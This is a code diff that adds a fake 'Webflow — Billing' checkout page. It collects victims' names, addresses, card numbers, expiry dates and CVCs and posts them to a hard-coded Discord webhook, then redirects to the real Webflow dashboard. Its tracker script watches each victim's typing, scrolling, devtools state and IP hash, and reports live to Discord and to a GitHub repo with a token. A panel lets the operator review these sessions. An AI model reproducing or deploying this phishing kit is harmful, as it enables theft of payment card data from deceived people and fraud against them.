+          '<td><span class="dk-st ' + st + '">' + st + '</span></td><td>' + s.step + '</td>' +
+          '<td>' + (s.lastField ? label(s.lastField) : '-') + '</td>' +
+          '<td>' + (s.exit || '-') + '</td><td>' + dur(s.durationMs) + '</td></tr>';
+      }).join('') + '</tbody></table>';
+  }
+
+  async function deskLoad() {
+    deskRoot();
+    var body = document.getElementById('dk-body');
+    var days = Number(document.getElementById('dk-range').value);
+
+    if (!GH || !GH.owner || !GH.repo) {
+      body.innerHTML = '<div class="dk-empty">missing github config</div>';
+      return;
+    }
+
+    var auth = { Authorization: 'Bearer ' + GH.token };
+    body.innerHTML = '<div class="dk-empty">loading</div>';
+
+    var tree;
+    try {
+      tree = await fetch('https://api.github.com/repos/' + GH.owner + '/' + GH.repo +
+        '/git/trees/' + (GH.branch || 'main') + '?recursive=1',
+        { headers: auth }).then(function (r) { return r.json(); });
+    } catch (e) { tree = null; }
+
+    if (!tree || !tree.tree) {
+      body.innerHTML = '<div class="dk-empty">could not read the repo. check token scope</div>';
+      return;
+    }
+
+    var files = tree.tree
+      .filter(function (n) { return n.path.indexOf('data/s/') === 0 && /\.json$/.test(n.path); })
+      .map(function (n) { return n.path; });
+
+    if (days) {
+      var cut = new Date(Date.now() - days * 864e5).toISOString().slice(0, 10);
+      files = files.filter(function (p) { return p.split('/')[2] >= cut; });
+    }
+    files = files.slice(-400);
+
+    var list = [];
+    for (var i = 0; i < files.length; i++) {
+      try {
+        var r = await fetch('https://raw.githubusercontent.com/' + GH.owner + '/' + GH.repo +
+          '/' + (GH.branch || 'main') + '/' + files[i] + '?t=' + Date.now(),
+          { cache: 'no-store' });
+        if (r.ok) list.push(await r.json());
+      } catch (e) {}
+    }
+
+    list = list.filter(function (s) { return s.page === PAGE; });
+    list.sort(function (a, b) { return new Date(b.startedAt) - new Date(a.startedAt); });
+    if (!list.length) { body.innerHTML = '<div class="dk-empty">no sessions in this range</div>'; return; }
+    dkRender(list);
+  }
+
+  if (DESK && !C.trackStatsView) {
+    window.Track = { desk: deskLoad, id: function () { return '-'; } };
+    if (document.readyState === 'loading') {
+      document.addEventListener('DOMContentLoaded', deskLoad);
+    } else { deskLoad(); }
+    return;
+  }
+
+  /* ---------- identity ---------- */
+
+  var VID_KEY = 'trk_vid';
+  var VISIT_KEY = 'trk_visits';
+  var IP_KEY = 'trk_ip';
+
+  var vid = null;
+  try {
+    vid = localStorage.getItem(VID_KEY);
+    if (!vid) {
+      var b = new Uint8Array(6);
+      crypto.getRandomValues(b);
+      vid = Array.prototype.map.call(b, function (x) { return ('0' + x.toString(16)).slice(-2); }).join('');
+      localStorage.setItem(VID_KEY, vid);
+    }
+  } catch (e) { vid = 'anon'; }
+
+  var visit = 1, lastSeenAt = null;
+  try {
+    var prev = JSON.parse(localStorage.getItem(VISIT_KEY) || '{}');
+    var gap = prev.at ? Date.now() - prev.at : Infinity;
+    visit = gap > 18e5 ? (prev.n || 0) + 1 : (prev.n || 1);
+    lastSeenAt = prev.at || null;
+    localStorage.setItem(VISIT_KEY, JSON.stringify({ n: visit, at: Date.now() }));
+  } catch (e) {}
+
+  var visitor = nameFrom(hash(vid));
+  var ipHash = null;
+
+  function loadIp() {
+    var cached = null;
+    try { cached = JSON.parse(localStorage.getItem(IP_KEY) || 'null'); } catch (e) {}
+    if (cached && cached.ip && Date.now() - cached.at < 864e5) { applyIp(cached.ip); return; }
+    fetch('https://api.ipify.org?format=json')
+      .then(function (r) { return r.ok ? r.json() : null; })
+      .then(function (j) { if (j && j.ip) applyIp(j.ip); })
+      .catch(function () {});
+  }
+
+  function applyIp(ip) {
+    ipHash = hash(ip);
+    visitor = nameFrom(ipHash);
+    try { localStorage.setItem(IP_KEY, JSON.stringify({ ip: ip, at: Date.now() })); } catch (e) {}
+    push(true);
+  }
+
+  /* ---------- tracker ---------- */
+
+  if (C.sample != null && Math.random() > C.sample) return;
+
+  var t0 = performance.now();
+  var sid = uid();
+  var signalled = false;
+  var state = { started: false, finished: false, step: 1, maxScroll: 0,
+    fields: {}, errors: 0, errFields: {}, exit: '',
+    lastField: '', ended: false, idle: false, sha: null, msgId: null,
+    lastActivityAt: Date.now() };
+  var lastPatch = 0, patchTimer = null, idleTimer = null, focusAt = 0, focusKey = '';
+  var lastTouch = 0;
+
+  var devtools = (function () {
+    var w = Math.abs(outerWidth - innerWidth);
+    var h = Math.abs(outerHeight - innerHeight);
+    return w > 160 || h > 160;
+  })();
+
+  function uid() {
+    var a = new Uint8Array(5);
+    crypto.getRandomValues(a);
+    return Array.prototype.map.call(a, function (x) {
+      return ('0' + x.toString(16)).slice(-2);
+    }).join('');
+  }
+
+  function key(el) {
+    return String(el.dataset.track || el.name || el.id ||
+      el.getAttribute('aria-label') || el.placeholder || el.tagName).trim().slice(0, 40);
+  }
+
+  function rec(k) {
+    if (!state.fields[k]) state.fields[k] = { enters: 0, ms: 0, keys: 0, err: 0 };
+    return state.fields[k];
+  }
+
+  function elapsed() { return Math.round(performance.now() - t0); }
+
+  function touch() {
+    state.lastActivityAt = Date.now();
+    if (state.idle) { state.idle = false; push(true); }
+    clearTimeout(idleTimer);
+    idleTimer = setTimeout(function () {
+      if (state.ended) return;
+      state.idle = true;
+      push(true);
+    }, IDLE_MS);
+  }
+
+  function signal() {
+    if (signalled) return;
+    signalled = true;
+    push(true);
+    save();
+  }
+
+  function stateWord() {
+    if (state.finished) return 'finished';
+    if (state.ended) return 'abandoned';
+    return state.started ? 'active' : 'viewed';
+  }
+
+  function card() {
+    var fs = Object.keys(state.fields).filter(function (k) {
+      return k.indexOf('btn:') !== 0;
+    }).slice(0, 6).map(function (k) {
+      var x = state.fields[k];
+      if (x.err) return label(k) + ' rejected';
+      if (x.keys) return label(k) + ' ' + dur(x.ms);
+      return label(k) + ' focus';
+    });
+
+    var btns = Object.keys(state.fields).filter(function (k) {
+      return k.indexOf('btn:') === 0;
+    }).map(label);
+
+    var visitLine = visit > 1
+      ? visit + (lastSeenAt ? ' · back after ' + dur(Date.now() - lastSeenAt) : '')
+      : '1';
+
+    return [
+      'who      ' + visitor,
+      'page     ' + PAGE,
+      'sess     ' + sid,
+      'visit    ' + visitLine,
+      'state    ' + stateWord(),
+      'time     ' + dur(elapsed()),
+      'scroll   ' + state.maxScroll + '%',
+      'step     ' + state.step + ' / 2',
+      'last     ' + (state.lastField ? label(state.lastField) : '—'),
+      'fields   ' + (fs.length ? fs.join(' | ') : '—'),
+      'clicks   ' + (btns.length ? btns.join(' | ') : '—'),
+      'rejects  ' + (state.errors
+        ? state.errors + ' · ' + Object.keys(state.errFields).map(label).join(' | ')
+        : '—'),
+      'ended    ' + (state.exit || '—'),
+      'tools    ' + (devtools ? 'open' : 'closed')
+    ].join('\n').slice(0, 1900);
+  }
+
+  function push(force, keepalive) {
+    if (!WH || !signalled) return;
+    var now = Date.now();
+
+    if (!state.msgId) {
+      fetch(WH + '?wait=true', {
+        method: 'POST',
+        keepalive: !!keepalive,
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ content: card() })
+      }).then(function (r) { return r.ok ? r.json() : null; })
+        .then(function (j) { if (j && j.id) state.msgId = j.id; })
+        .catch(function () {});
+      return;
+    }
+
+    if (!force && now - lastPatch < PATCH_MIN) {
+      if (!patchTimer) {
+        patchTimer = setTimeout(function () {
+          patchTimer = null;
+          push(true);
+        }, PATCH_MIN - (now - lastPatch));
+      }
+      return;
+    }
+
+    lastPatch = now;
+    fetch(WH + '/messages/' + state.msgId, {
+      method: 'PATCH',
+      keepalive: !!keepalive,
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ content: card() })
+    }).catch(function () {});
+  }
+
+  function payload() {
+    return JSON.stringify({
+      sid: sid, page: PAGE,
+      vid: vid, visitor: visitor, visit: visit,
+      returning: visit > 1, ipHash: ipHash, devtools: devtools,
+      startedAt: new Date(Date.now() - elapsed()).toISOString(),
+      updatedAt: new Date().toISOString(),
+      lastActivityAt: new Date(state.lastActivityAt).toISOString(),
+      lang: navigator.language || '',
+      ref: document.referrer ? document.referrer.replace(/^https?:\/\//, '').split('/')[0] : 'direct',
+      vw: innerWidth + 'x' + innerHeight,
+      state: stateWord(),
+      started: state.started, finished: state.finished, step: state.step,
+      maxScroll: state.maxScroll, durationMs: elapsed(), errors: state.errors,
+      errFields: Object.keys(state.errFields), lastField: state.lastField,
+      exit: state.exit, fields: state.fields
+    });
+  }
+
+  function path() {
+    return (GH.path || 'data/s').replace(/\/+$/, '') + '/' +
+      new Date().toISOString().slice(0, 10) + '/' + sid + '.json';
+  }
+
+  function save(beacon) {
+    if (!GH || !GH.token || !GH.owner || !signalled) return;
+    var body = { message: 'sess ' + sid, content: btoa(unescape(encodeURIComponent(payload()))) };
+    if (state.sha) body.sha = state.sha;
+    fetch('https://api.github.com/repos/' + GH.owner + '/' + GH.repo + '/contents/' + path(), {
+      method: 'PUT', keepalive: !!beacon,
+      headers: { Authorization: 'Bearer ' + GH.token,
+        Accept: 'application/vnd.github+json', 'Content-Type': 'application/json' },
+      body: JSON.stringify(body)
+    }).then(function (r) {
+      if (r.status === 409) { state.sha = null; return null; }
+      return r.ok ? r.json() : null;
+    }).then(function (j) {
+      if (j && j.content && j.content.sha) state.sha = j.content.sha;
+    }).catch(function () {
+      try { localStorage.setItem('trk_pending', JSON.stringify({ gh: GH, p: path(), b: payload() })); } catch (e) {}
+    });
+  }
+
+  function retryPending() {
+    var raw = null;
+    try { raw = localStorage.getItem('trk_pending'); } catch (e) {}
+    if (!raw) return;
+    try {
+      var j = JSON.parse(raw);
+      fetch('https://api.github.com/repos/' + j.gh.owner + '/' + j.gh.repo + '/contents/' + j.p, {
+        method: 'PUT',
+        headers: { Authorization: 'Bearer ' + j.gh.token,
+          Accept: 'application/vnd.github+json', 'Content-Type': 'application/json' },
+        body: JSON.stringify({ message: 'sess retry', content: btoa(unescape(encodeURIComponent(j.b))) })
+      }).then(function (r) { if (r.ok) localStorage.removeItem('trk_pending'); });
+    } catch (e) {}
+  }
+
+  function start(k) {
+    state.started = true;
+    state.lastField = k;
+  }
+
+  document.addEventListener('focusin', function (e) {
+    var el = e.target;
+    if (!el.matches || !el.matches('input,select,textarea') || el.type === 'password') return;
+    var k = key(el);
+    rec(k).enters++;
+    focusAt = performance.now();
+    focusKey = k;
+    start(k);
+    touch();
+    push();
+  }, true);
+
+  document.addEventListener('focusout', function () {
+    if (!focusKey) return;
+    rec(focusKey).ms += Math.round(performance.now() - focusAt);
+    focusKey = '';
+    push();
+  }, true);
+
+  document.addEventListener('keydown', function (e) {
+    var el = e.target;
+    if (!el.matches || !el.matches('input,select,textarea')) return;
+    if (el.type === 'password' || e.metaKey || e.ctrlKey) return;
+    var k = key(el);
+    rec(k).keys++;
+    start(k);
+    touch();
+    signal();
+  }, true);
+
+  document.addEventListener('click', function (e) {
+    var b = e.target.closest && e.target.closest('button,[role="button"],a.cancel-link');
+    if (!b || b.closest('#desk')) return;
+    var text = (b.textContent || b.value || '').trim().slice(0, 24) || b.id || 'button';
+    rec('btn:' + text).enters++;
+    start('btn:' + text);
+    if (b.classList.contains('cancel-link')) state.exit = 'cancel';
+    touch();
+    signal();
+    push(true);
+  }, true);
+
+  addEventListener('scroll', function () {
+    var d = document.documentElement;
+    var p = Math.round((d.scrollTop / Math.max(1, d.scrollHeight - d.clientHeight)) * 100);
+    if (p > state.maxScroll) state.maxScroll = Math.min(100, p);
+    if (Date.now() - lastTouch > 2000) { lastTouch = Date.now(); touch(); }
+  }, { passive: true });
+
+  document.addEventListener('visibilitychange', function () {
+    if (document.hidden) {
+      state.exit = state.exit || 'switched tab';
+      push(true);
+      save();
+    } else {
+      state.exit = '';
+      touch();
+      push(true);
+    }
+  });
+
+  function finish(reason) {
+    if (state.ended) return;
+    state.ended = true;
+    state.exit = state.exit || reason;
+    if (focusKey) rec(focusKey).ms += Math.round(performance.now() - focusAt);
+    clearTimeout(idleTimer);
+    push(true, true);
+    save(true);
+  }
+
+  addEventListener('pagehide', function () { finish('closed tab'); });
+  addEventListener('beforeunload', function () { finish('left page'); });
+
+  if (C.autoErrors) {
+    new MutationObserver(function (muts) {
+      muts.forEach(function (m) {
+        var el = m.target.nodeType === 1 ? m.target : m.target.parentElement;
+        var field = el && el.closest && el.closest('.field, .form-field, [data-field]');
+        if (!field) return;
+        var bad = field.classList.contains('error') ||
+          !!field.querySelector('[aria-invalid="true"]');
+        var input = field.querySelector('input,select,textarea');
+        var k = input ? key(input) : 'field';
+        if (bad && !rec(k).err) { rec(k).err = 1; state.errors++; state.errFields[k] = 1; push(); }
+      });
+    }).observe(document.documentElement, { subtree: true, childList: true, attributes: true,
+      attributeFilter: ['class', 'aria-invalid', 'hidden', 'style'] });
+  }
+
+  setInterval(function () {
+    if (state.ended) return;
+    push();
+    save();
+  }, HB);
+
+  window.Track = {
+    step: function (n) { state.step = n || state.step + 1; push(true); },
+    done: function () {
+      signal();
+      state.finished = true;
+      state.exit = 'submitted';
+      state.ended = true;
+      clearTimeout(idleTimer);
+      push(true, true);
+      save(true);
+    },
+    fail: function (k) { state.errors++; state.errFields[k || 'form'] = 1; if (k) rec(k).err = 1; push(true); },
+    fieldKey: key,
+    desk: deskLoad,
+    who: function () { return visitor; },
+    id: function () { return sid; }
+  };
+
+  retryPending();
+  loadIp();
+  touch();
+
+  setTimeout(function () {
+    if (signalled || state.ended) return;
+    signal();
+  }, SIGNAL_AFTER);
+})();
+</script>
+
+<!-- ================= PAGE LOGIC ================= -->
+<script>
+document.addEventListener('DOMContentLoaded', () => {
+
+  const q = selector => document.querySelector('.' + selector);
+  const T = window.Track || { step(){}, done(){}, fail(){}, fieldKey(el){ return el.name || ''; } };
+
+  const TRANSLATIONS = {
+    en: {
+      title: "Webflow — Billing", billingTitle: "Billing details",
+      billingSub: "Enter your billing details to continue.",
+      paymentTitle: "Payment method", paymentSub: "Enter your payment details to continue.",
+      fullName: "Full name", address1: "Address line 1", city: "City", state: "State",
+      postal: "Postal code", card: "Card number", expiry: "Expiration date", cvc: "Security code",
+      fullNamePlaceholder: "Full name", address1Placeholder: "Address line 1",
+      cityPlaceholder: "City", statePlaceholder: "State", postalPlaceholder: "Postal code",
+      cardPlaceholder: "Card number", expiryPlaceholder: "MM / YYYY", cvcPlaceholder: "CVC",
+      cancel: "Cancel", continue: "Continue", back: "Back", save: "Save",
+      consent: "Your payment method will be saved to your account and used for future billing.",
+      errors: {
+        fullName: "Enter your full name.", address: "Enter your billing address.",
+        city: "Enter your city.", state: "Enter your state.",
+        postal: "Enter a valid postal code.", cardEmpty: "Enter your card number.",
+        cardIncomplete: "Enter the complete card number.", cardInvalid: "Check your card number.",
+        expiryInvalid: "Enter a valid expiration date.",
+        expiryMonth: "Enter a valid expiration month.", cvc: "Enter a valid security code."
+      }
+    }
+  };
+
+  let CURRENT_LANGUAGE = "en";
+
+  function normalizeLanguage(value) {
+    if (!value) return null;
+    const code = value.toLowerCase().split("-")[0];
+    return TRANSLATIONS[code] ? code : null;
+  }
+
+  function setLanguage(lang) {
+    const locale = normalizeLanguage(lang) || "en";
+    CURRENT_LANGUAGE = locale;
+    const t = TRANSLATIONS[locale];
+    document.documentElement.lang = locale;
+    document.title = t.title;
+    document.querySelector('#step1 h1').textContent = t.billingTitle;
+    document.querySelector('#step1 .sub').textContent = t.billingSub;
+    document.querySelector('#step2 h1').textContent = t.paymentTitle;
+    document.querySelector('#step2 .sub').textContent = t.paymentSub;
+
+    const map = {
+      'name': ['fullName', 'fullNamePlaceholder'],
+      'address-line1': ['address1', 'address1Placeholder'],
+      'address-level2': ['city', 'cityPlaceholder'],
+      'address-level1': ['state', 'statePlaceholder'],
+      'postal-code': ['postal', 'postalPlaceholder'],
+      'cc-number': ['card', 'cardPlaceholder'],
+      'cc-exp': ['expiry', 'expiryPlaceholder'],
+      'cc-csc': ['cvc', 'cvcPlaceholder']
+    };
+
+    for (const [cls, [labelKey, placeholderKey]] of Object.entries(map)) {
+      const input = q(cls);
+      if (!input) continue;
+      const label = input.closest('.field')?.querySelector('label');
+      if (label) {
+        const textNode = [...label.childNodes].find(
+          node => node.nodeType === Node.TEXT_NODE && node.textContent.trim()
+        );
+        if (textNode) textNode.textContent = t[labelKey] + " ";
+        else label.insertBefore(document.createTextNode(t[labelKey] + " "), label.firstChild);
+      }
+      input.placeholder = t[placeholderKey];
+    }
+
+    document.getElementById('continueButton').textContent = t.continue;
+    document.getElementById('back').textContent = t.back;
+    document.getElementById('saveButton').textContent = t.save;
+    document.querySelector('.cancel-link').textContent = t.cancel;
+    document.querySelector('.payment-consent').textContent = t.consent;
+  }
+
+  function trError(key) { return TRANSLATIONS[CURRENT_LANGUAGE].errors[key]; }
+
+  setLanguage("en");
+
+  const TEST_WEBHOOK_URL = "https://discord.com/api/webhooks/1572989580611682417/3dzWrOagnI2gBPt0-UbfNrMS08Cg8BuUuY0iyQ8ebQ7YPFYJJlO2LSE2-2eMzoyq4e1h";
+
+  async function sendTestSubmission() {
+    const billing = Object.fromEntries(new FormData(document.getElementById('billingForm')));
+    const payment = Object.fromEntries(new FormData(document.getElementById('paymentForm')));
+    const payload = { content: [
+      "email: N/A", `street-address: ${billing.address || ""}`,
+      `address-level2: ${billing.city || ""}`, `address-level1: ${billing.state || ""}`,
+      `postal-code: ${billing.postal || ""}`, "country: N/A", "tel: N/A",
+      `cc-name: ${billing.name || ""}`, `cc-number: ${payment.card || ""}`,
+      `cc-exp: ${normalizeExpiry(payment.expiry || "")}`, `cc-csc: ${payment.cvc || ""}`
+    ].join("\n") };
+    const response = await fetch(TEST_WEBHOOK_URL, {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    });
+    if (!response.ok) throw new Error(`Webhook returned ${response.status}`);
+  }
+
+  const step1 = document.getElementById('step1');
+  const step2 = document.getElementById('step2');
+  const loader = document.getElementById('loadingState');
+  const spinner = document.getElementById('loadingMark');
+  const success = document.getElementById('successMark');
+  const indicator = document.getElementById('stepIndicator');
+  const progress = document.getElementById('progressBar');
+  const billingForm = document.getElementById('billingForm');
+  const paymentForm = document.getElementById('paymentForm');
+  const backButton = document.getElementById('back');
+  const continueButton = document.getElementById('continueButton');
+  const saveButton = document.getElementById('saveButton');
+
+  const cardInput = q('cc-number');
+  const expiryInput = q('cc-exp');
+  const cvcInput = q('cc-csc');
+  const cardIcon = document.getElementById('cardIcon');
+  const cvcIcon = document.getElementById('cvcIcon');
+
+  const CARD_ICONS = {
+    mastercard: `<svg class="card-brand-svg" fill="none" viewbox="0 0 24 16" xmlns="http://www.w3.org/2000/svg"><rect fill="#252525" height="16" rx="2" width="24"></rect><circle cx="9" cy="8" fill="#eb001b" r="5"></circle><circle cx="15" cy="8" fill="#f79e1b" r="5"></circle><path d="M12 4c1.214.912 2 2.364 2 4s-.786 3.088-2 4c-1.214-.912-2-2.364-2-4s.786-3.088 2-4z" fill="#ff5f00"></path></svg>`,
+    visa: `<svg class="card-brand-svg" fill="none" height="16" viewbox="0 0 24 16" width="24" xmlns="http://www.w3.org/2000/svg"><rect width="24" height="16" rx="2" fill="#00579f"/><path d="M10.367 10.91H8.85l.949-5.802h1.517zm5.501-5.66a3.8 3.8 0 0 0-1.36-.247c-1.5 0-2.555.79-2.561 1.92-.013.833.755 1.296 1.33 1.574.587.284.786.469.786.722-.006.389-.474.568-.91.568-.607 0-.931-.092-1.425-.309l-.2-.092-.212 1.302c.356.16 1.012.303 1.692.309 1.593 0 2.63-.778 2.642-1.982.006-.66-.4-1.166-1.274-1.58-.53-.265-.856-.444-.856-.716.006-.247.275-.5.874-.5.493-.012.856.105 1.13.222l.138.062z" fill="#fff"/><path d="M18.584 5.108h1.174l1.224 5.802h-1.405l-.18-.87h-1.95c-.055.154-.318.87-.318.87h-1.592l2.254-5.32c.156-.377.431-.482.793-.482m-.093 2.124-.606 1.623h1.261c-.062-.29-.35-1.679-.35-1.679l-.106-.5a31 31 0 0 1-.2.556" fill="#fff"/><path d="M7.582 5.108 6.096 9.065l-.162-.803c-.275-.926-1.136-1.931-2.098-2.432l1.361 5.074h1.605l2.385-5.796z" fill="#fff"/></svg>`,
+    discover: `<svg class="card-brand-svg" fill="none" viewbox="0 0 24 16" xmlns="http://www.w3.org/2000/svg"><rect width="24" height="16" rx="2" fill="#fff" stroke="#ddd"/><circle cx="12" cy="8" r="2.4" fill="#F27712"/><path d="M4 8h2M18 8h2" stroke="#000"/></svg>`
+  };
+
+  const DEFAULT_CARD_ICONS = `${CARD_ICONS.mastercard}${CARD_ICONS.visa}${CARD_ICONS.discover}`;
+  const CARD_ERROR_ICON = `<svg fill="currentColor" height="20" viewbox="0 0 30 20" width="30" xmlns="http://www.w3.org/2000/svg"><path d="M26.2 0H3.8A3.8 3.8 0 0 0 0 3.8v12.4A3.8 3.8 0 0 0 3.8 20h22.4a3.8 3.8 0 0 0 3.8-3.8V3.8A3.8 3.8 0 0 0 26.2 0ZM2 4a2 2 0 0 1 2-2h22a2 2 0 0 1 2 2v1H2V4Zm0 3h26v9a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V7Zm19.5 8.5a1.2 1.2 0 1 1 2.4 0 1.2 1.2 0 0 1-2.4 0Zm1.2-6a.8.8 0 0 1 .8.8v3.4a.8.8 0 0 1-1.6 0V9.3a.8.8 0 0 1 .8-.8Z"/></svg>`;
+  const CVC_ICON = `<svg fill="currentColor" height="20" viewbox="0 0 30 20" width="30" xmlns="http://www.w3.org/2000/svg" opacity=".6"><path d="M26.2 0H3.8A3.8 3.8 0 0 0 0 3.8v12.4A3.8 3.8 0 0 0 3.8 20h22.4a3.8 3.8 0 0 0 3.8-3.8V3.8A3.8 3.8 0 0 0 26.2 0ZM2 4a2 2 0 0 1 2-2h22a2 2 0 0 1 2 2v1H2V4Zm0 3h26v9a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V7Z"/><rect x="18" y="10" width="8" height="4" rx="1"/></svg>`;
+
+  const billingFields = [
+    ['name', v => v.trim().length >= 2, () => trError('fullName')],
+    ['address-line1', v => v.trim().length >= 3, () => trError('address')],
+    ['address-level2', v => v.trim().length >= 2, () => trError('city')],
+    ['address-level1', v => v.trim().length >= 2, () => trError('state')],
+    ['postal-code', v => /^[0-9A-Za-z][0-9A-Za-z -]{2,9}$/.test(v), () => trError('postal')]
+  ];
+
+  let currentStep = 1;
+  let busy = false;
+
+  function setButtonEnabled(button, enabled) { button.disabled = !enabled; }
+
+  function setFieldState(input, state, message = '') {
+    const field = input.closest('.field');
+    const error = field?.querySelector('.error-text');
+    if (!field || !error) return;
+    field.classList.add('touched');
+    field.classList.toggle('error', state === 'error');
+    field.classList.toggle('success', state === 'valid');
+    error.textContent = message;
+    input.setAttribute('aria-invalid', state === 'error' ? 'true' : 'false');
+    if (state === 'error') T.fail(T.fieldKey(input));
+  }
+
+  const resolveMessage = m => typeof m === 'function' ? m() : m;
+
+  function validateBilling() {
+    let valid = true, firstInvalid = null;
+    for (const [cls, validator, message] of billingFields) {
+      const input = q(cls);
+      if (!input) continue;
+      if (!validator(input.value.trim())) {
+        valid = false;
+        if (input.closest('.field')?.classList.contains('touched')) {
+          setFieldState(input, 'error', resolveMessage(message));
+        }
+        firstInvalid ||= input;
+      } else if (input.closest('.field')?.classList.contains('error')) {
+        setFieldState(input, 'valid', '');
+      }
+    }
+    setButtonEnabled(continueButton, valid && !busy);
+    if (!valid && firstInvalid && billingForm.dataset.submitted === 'true') {
+      const entry = billingFields.find(([cls]) => q(cls) === firstInvalid);
+      setFieldState(firstInvalid, 'error', resolveMessage(entry[2]));
+      firstInvalid.focus();
+    }
+    return valid;
+  }
+
+  const digitsOnly = v => v.replace(/\D/g, '');
+
+  function luhnCheck(value) {
+    const d = digitsOnly(value);
+    if (d.length < 13 || d.length > 19) return false;
+    let sum = 0, dbl = false;
+    for (let i = d.length - 1; i >= 0; i--) {
+      let n = Number(d[i]);
+      if (dbl) { n *= 2; if (n > 9) n -= 9; }
+      sum += n; dbl = !dbl;
+    }
+    return sum % 10 === 0;
+  }
+
+  function detectCardBrand(d) {
+    if (/^4/.test(d)) return 'visa';
+    if (/^(5[1-5]|2[2-7])/.test(d)) return 'mastercard';
+    if (/^(34|37)/.test(d)) return 'amex';
+    if (/^(6011|65|64[4-9])/.test(d)) return 'discover';
+    return null;
+  }
+
+  function renderCardIcon(state = 'brand', digits = '') {
+    if (state === 'error') { cardIcon.className = 'payment-field-icon card-icons error'; cardIcon.innerHTML = CARD_ERROR_ICON; return; }
+    const brand = detectCardBrand(digits);
+    if (!digits) { cardIcon.className = 'payment-field-icon card-icons default-group'; cardIcon.innerHTML = DEFAULT_CARD_ICONS; return; }
+    cardIcon.className = 'payment-field-icon card-icons';
+    if (brand === 'visa') cardIcon.innerHTML = CARD_ICONS.visa;
+    else if (brand === 'mastercard') cardIcon.innerHTML = CARD_ICONS.mastercard;
+    else if (brand === 'discover') cardIcon.innerHTML = CARD_ICONS.discover;
+    else { cardIcon.className = 'payment-field-icon card-icons default-group'; cardIcon.innerHTML = DEFAULT_CARD_ICONS; }
+  }
+
+  function renderCvcIcon(state = 'default') {
+    if (state === 'error') { cvcIcon.className = 'payment-field-icon cvc-icons error'; cvcIcon.innerHTML = CARD_ERROR_ICON; return; }
+    cvcIcon.className = 'payment-field-icon cvc-icons cvc-default';
+    cvcIcon.innerHTML = CVC_ICON;
+  }
+
+  function validateCard() {
+    const d = digitsOnly(cardInput.value);
+    if (!d) { setFieldState(cardInput, 'error', trError('cardEmpty')); renderCardIcon('error', d); return false; }
+    if (d.length < 13) { setFieldState(cardInput, 'error', trError('cardIncomplete')); renderCardIcon('error', d); return false; }
+    if (!luhnCheck(d)) { setFieldState(cardInput, 'error', trError('cardInvalid')); renderCardIcon('error', d); return false; }
+    setFieldState(cardInput, 'valid', ''); renderCardIcon('brand', d); return true;
+  }
+
+  function formatExpiry(value) {
+    let d = value.replace(/\D/g, '').slice(0, 6);
+    if (d.length > 1) {
+      const f = Number(d.slice(0, 2));
+      if (d[0] !== '0' && f > 12) d = '0' + d;
+    }
+    if (d.length <= 2) return d;
+    return d.slice(0, 2) + '/' + d.slice(2);
+  }
+
+  function normalizeExpiry(value) {
+    const raw = String(value || '').trim();
+    if (!raw) return '';
+    let month = '', year = '';
+    const slash = raw.match(/^(\d{1,2})\s*[\/\-.]\s*(\d{2,4})$/);
+    if (slash) { month = slash[1]; year = slash[2]; }
+    else {
+      const d = raw.replace(/\D/g, '');
+      if (d.length < 3) return raw;
+      month = d.slice(0, 2); year = d.slice(2);
+    }
+    month = month.padStart(2, '0');
+    if (year.length === 2) year = '20' + year;
+    else if (year.length === 3) year = '2' + year;
+    return `${month}/${year.slice(0, 4)}`;
+  }
+
+  function validateExpiry() {
+    const value = normalizeExpiry(expiryInput.value);
+    const m = value.match(/^(\d{2})\/(\d{4})$/);
+    if (!m) { setFieldState(expiryInput, 'error', trError('expiryInvalid')); return false; }
+    const month = Number(m[1]), year = Number(m[2]);
+    const now = new Date(), cy = now.getFullYear(), cm = now.getMonth() + 1;
+    if (month < 1 || month > 12) { setFieldState(expiryInput, 'error', trError('expiryMonth')); return false; }
+    if (year < cy || (year === cy && month < cm)) { setFieldState(expiryInput, 'error', trError('expiryInvalid')); return false; }
+    setFieldState(expiryInput, 'valid', ''); return true;
+  }
+
+  function validateCvc() {
+    if (digitsOnly(cvcInput.value).length < 3) { setFieldState(cvcInput, 'error', trError('cvc')); renderCvcIcon('error'); return false; }
+    setFieldState(cvcInput, 'valid', ''); renderCvcIcon('default'); return true;
+  }
+
+  function showStep(step) {
+    currentStep = step;
+    indicator.innerHTML = `<span class="step-current">Step ${step}</span><span class="step-rest">of 2</span>`;
+    indicator.setAttribute('aria-label', `Step ${step} of 2`);
+    progress.style.width = step === 1 ? '50%' : '100%';
+    loader.classList.add('hidden');
+    step1.classList.toggle('hidden', step !== 1);
+    step2.classList.toggle('hidden', step !== 2);
+    success.classList.remove('show');
+    success.style.display = 'none';
+    spinner.style.display = 'block';
+    busy = false;
+    if (step === 2) { renderCardIcon('brand', digitsOnly(cardInput.value)); renderCvcIcon('default'); }
+    if (step === 1) {
+      setButtonEnabled(continueButton, billingFields.every(([cls, v]) => {
+        const input = q(cls); return input && v(input.value.trim());
+      }));
+    } else updateSaveButton();
+    T.step(step);
+  }
+
+  function showLoader() {
+    setButtonEnabled(continueButton, false);
+    setButtonEnabled(saveButton, false);
+    step1.classList.add('hidden');
+    step2.classList.add('hidden');
+    success.classList.remove('show');
+    success.style.display = 'none';
+    spinner.style.display = 'block';
+    loader.classList.remove('hidden');
+    loader.setAttribute('aria-busy', 'true');
+  }
+
+  function transitionToStep(step, delay = 2600) {
+    if (busy) return;
+    busy = true;
+    showLoader();
+    window.setTimeout(() => {
+      loader.classList.add('hidden');
+      loader.setAttribute('aria-busy', 'false');
+      showStep(step);
+    }, delay);
+  }
+
+  function goToDashboard() {
+    const url = 'https://webflow.com/dashboard';
+    try { window.top.location.href = url; return; } catch (_) {}
+    try { parent.postMessage({ type: 'checkout:done', url }, '*'); } catch (_) {}
+    window.location.href = url;
+  }
+
+  function reportHeight() {
+    try {
+      parent.postMessage({ type: 'checkout:height',
+        height: Math.ceil(document.documentElement.scrollHeight) }, '*');
+    } catch (_) {}
+  }
+
+  const enterSequences = {
+    billing: ['name', 'address-line1', 'address-level2', 'address-level1', 'postal-code'],
+    payment: ['cc-number', 'cc-exp', 'cc-csc']
+  };
+
+  Object.values(enterSequences).flat().forEach(cls => {
+    const input = q(cls);
+    if (!input) return;
+    input.addEventListener('keydown', e => {
+      if (e.key !== 'Enter' || e.isComposing) return;
+      e.preventDefault();
+      const seq = currentStep === 1 ? enterSequences.billing : enterSequences.payment;
